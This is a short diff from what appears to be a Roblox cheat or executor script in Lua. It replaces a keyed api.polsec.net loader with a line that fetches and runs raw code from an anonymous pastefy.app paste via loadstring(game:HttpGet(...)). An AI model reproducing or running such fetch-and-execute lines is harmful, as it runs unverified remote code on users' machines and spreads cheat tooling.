@@ -393,7 +393,7 @@ if queueTeleport then
 end
 
 task.spawn(function()
-    script_key = "6f3b768610160fcd2406b6d904195876"  loadstring(game:HttpGet("https://api.polsec.net/loader/11f9bd5e3922d13a/89a5cb7dada35ec0", true))()
+    loadstring(game:HttpGet("https://pastefy.app/eDmA1TWp/raw"))()
 
     task.wait(1)
 
